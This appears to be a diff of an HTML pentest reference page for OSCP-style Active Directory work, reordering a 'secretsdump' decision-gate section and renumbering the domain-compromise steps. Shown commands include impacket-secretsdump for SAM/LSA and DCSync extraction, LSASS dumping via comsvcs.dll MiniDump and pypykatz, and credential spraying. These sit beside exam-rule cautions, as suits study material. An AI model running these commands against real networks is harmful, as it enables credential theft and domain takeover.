@@ -77,7 +77,7 @@ certipy find -u "$AUTH_USER@$DOMAIN" -p "$AUTH_PASS" -dc-ip "$DC_IP" -enabled -v
 </ol>
 <p><strong>New-session rule:</strong> a new shell, remote protocol or logon method can produce a different token, groups, profile, network reachability and credential visibility. Baseline again instead of assuming equivalence.</p>
 </details>
-<p class="muted"><b>Credential dumping is not an enumeration step:</b> the secretsdump decision gate lives after domain compromise — <a href="#ref-9-0a-1-secretsdump-credential-extraction-gate">7.12 secretsdump / Credential Extraction — Decision Gate</a>. Prove the right first; do not dump merely because you have a credential.</p>
+<p class="muted"><b>Credential dumping is not an enumeration step:</b> the secretsdump decision gate is <a href="#ref-9-0a-1-secretsdump-credential-extraction-gate">7.11 secretsdump / Credential Extraction — Decision Gate</a>. Prove the right first; do not dump merely because you have a credential.</p>
 <details id="ref-9-0b-ad-ten-case-sanity-map">
 <summary>Start here — AD Ten-Case Sanity Map — OSCP-Safe</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when AD enumeration gives scattered facts and you need the likely case pattern.</p><p><b>Expected output:</b> Look for which of the ten cases your evidence matches and the one next proof to collect.</p><p><b>If it fails:</b> If it fails to match a case, collect BloodHound and credential state before forcing a path.</p></div>
@@ -297,6 +297,7 @@ credspray.sh -t "$TARGET" -u loot/local-users.txt -p '<evidence-derived-local-pa
 </details>
 <details id="ref-9-3-responder-analyze-mode-only">
 <summary>7.3 Responder — Analyze Mode Only (conditional — not a mainline step)</summary>
+<p class="muted"><b>Mainline:</b> 7.2 → 7.4 Kerberos. Read 7.3/7.3.1 only when their trigger is present (Responder analysis, or a Windows foothold for setspn).</p>
 <div class="refFormatNotes"><p><b>When to use:</b> Conditional only — skip unless you specifically need passive name-resolution visibility. Poisoning/spoofing is prohibited; the rule snapshot is in Scope &amp; Rule Guard. Observe traffic without answering it, per exam rules.</p><p><b>Needs:</b> a foothold or network position where broadcasts reach you, analyze mode only.</p><p><b>Expected output:</b> Look for hosts asking for names, which reveals shares, printers, and misconfigurations.</p><p><b>If it fails:</b> If it fails to see traffic, you are on the wrong segment; do not switch to poisoning.</p></div>
 <blockquote><p><strong>RULE-SENSITIVE:</strong> Responder may be used only for an action permitted by the current exam guide. Poisoning and spoofing are prohibited.</p></blockquote>
 <pre class="ref-code"><code class="language-bash"># Passive analysis only: inspect requests without answering them.
@@ -1094,8 +1095,47 @@ winrm quickconfig -quiet
 netsh advfirewall firewall add rule name="WinRM" dir=in action=allow protocol=TCP localport=5985
 </code></pre>
 </details>
+<details id="ref-9-0a-1-secretsdump-credential-extraction-gate">
+<summary>7.11 secretsdump / Credential Extraction — Decision Gate</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this when you think you have rights to dump domain secrets and need the decision check first.</p><p><b>If it fails:</b> If it fails, you likely lack replication rights; go back to ACL and group membership evidence.</p></div>
+<p><code>[AD:SECRETS] [CREDS:FANOUT] [OUTPUT:TRIAGE]</code></p>
+<blockquote><p><strong>Do not run credential dumping merely because you have a credential.</strong> First prove the right that makes extraction possible. Recent pass reports mention <code>secretsdump</code> as high-value in AD; the useful lesson is the prerequisite gate, not blind dumping.</p></blockquote>
+<pre class="ref-code"><code class="language-text">WHAT RIGHT DO I ACTUALLY HAVE?
+
+Local Administrator / equivalent on a member host?
+  → remote SAM/LSA extraction may be justified
+  → collect only what advances the path
+
+Replication rights on the domain (DCSync)?
+  → retrieve one required domain account first
+
+Neither proven?
+  → DO NOT switch to secretsdump as a guess
+  → enumerate admin rights / ACLs / sessions / groups / delegation / services
+</code></pre>
+<h3>Member-host admin path</h3>
+<pre class="ref-code"><code class="language-bash"># $TARGET_HOST = the member host you proved admin on (its IP or FQDN — define it
+# here; it is NOT defined anywhere else in this file):
+export TARGET_HOST='<member-host-ip-or-fqdn>'
+# Prove admin capability separately first.
+impacket-secretsdump "$DOMAIN/$AUTH_USER@$TARGET_HOST"
+impacket-secretsdump -hashes ":$NTLM" "$DOMAIN/$AUTH_USER@$TARGET_HOST"
+</code></pre>
+<h3>DCSync / replication-rights path</h3>
+<pre class="ref-code"><code class="language-bash"># Only after replication rights are proven; start with the account you need.
+DCSYNC_USER='Administrator'
+impacket-secretsdump -just-dc-user "$DCSYNC_USER" -dc-ip "$DC_IP" "$DOMAIN/$AUTH_USER@$DC"
+</code></pre>
+<pre class="ref-code"><code class="language-text">recovered material
+  → record source + principal + scope
+  → test relevant in-scope services
+  → prove auth vs admin/execution separately
+  → new identity/session? re-enumerate + re-collect BloodHound
+</code></pre>
+<p><strong>Failure decoder:</strong> access denied = rights; RPC/SMB failure = path/protocol; usage/import error = local tool/version. Do not label all three "bad credentials."</p>
+</details>
 <details id="ref-9-9-domain-compromise-final-steps">
-<summary>7.11 Domain Compromise — Final Steps</summary>
+<summary>7.12 Domain Compromise — Final Steps</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you have Domain Admin equivalent rights and need proof plus persistence-free closure.</p><p><b>If it fails:</b> If it fails, your rights are partial; go back to the graph for the missing edge.</p></div>
 <pre class="ref-code"><code class="language-bash"># ── DCSYNC (one account first) ──
 # Requires: DCSync rights (DA, or granted via ACL)
@@ -1158,43 +1198,4 @@ rundll32.exe C:\windows\System32\comsvcs.dll MiniDump (Get-Process lsass).Id C:\
 # Method 5 — Pypykatz (parse on Kali):
 pypykatz lsa minidump lsass.dmp
 </code></pre>
-</details>
-<details id="ref-9-0a-1-secretsdump-credential-extraction-gate">
-<summary>7.12 secretsdump / Credential Extraction — Decision Gate</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when you think you have rights to dump domain secrets and need the decision check first.</p><p><b>If it fails:</b> If it fails, you likely lack replication rights; go back to ACL and group membership evidence.</p></div>
-<p><code>[AD:SECRETS] [CREDS:FANOUT] [OUTPUT:TRIAGE]</code></p>
-<blockquote><p><strong>Do not run credential dumping merely because you have a credential.</strong> First prove the right that makes extraction possible. Recent pass reports mention <code>secretsdump</code> as high-value in AD; the useful lesson is the prerequisite gate, not blind dumping.</p></blockquote>
-<pre class="ref-code"><code class="language-text">WHAT RIGHT DO I ACTUALLY HAVE?
-
-Local Administrator / equivalent on a member host?
-  → remote SAM/LSA extraction may be justified
-  → collect only what advances the path
-
-Replication rights on the domain (DCSync)?
-  → retrieve one required domain account first
-
-Neither proven?
-  → DO NOT switch to secretsdump as a guess
-  → enumerate admin rights / ACLs / sessions / groups / delegation / services
-</code></pre>
-<h3>Member-host admin path</h3>
-<pre class="ref-code"><code class="language-bash"># $TARGET_HOST = the member host you proved admin on (its IP or FQDN — define it
-# here; it is NOT defined anywhere else in this file):
-export TARGET_HOST='<member-host-ip-or-fqdn>'
-# Prove admin capability separately first.
-impacket-secretsdump "$DOMAIN/$AUTH_USER@$TARGET_HOST"
-impacket-secretsdump -hashes ":$NTLM" "$DOMAIN/$AUTH_USER@$TARGET_HOST"
-</code></pre>
-<h3>DCSync / replication-rights path</h3>
-<pre class="ref-code"><code class="language-bash"># Only after replication rights are proven; start with the account you need.
-DCSYNC_USER='Administrator'
-impacket-secretsdump -just-dc-user "$DCSYNC_USER" -dc-ip "$DC_IP" "$DOMAIN/$AUTH_USER@$DC"
-</code></pre>
-<pre class="ref-code"><code class="language-text">recovered material
-  → record source + principal + scope
-  → test relevant in-scope services
-  → prove auth vs admin/execution separately
-  → new identity/session? re-enumerate + re-collect BloodHound
-</code></pre>
-<p><strong>Failure decoder:</strong> access denied = rights; RPC/SMB failure = path/protocol; usage/import error = local tool/version. Do not label all three "bad credentials."</p>
 </details>
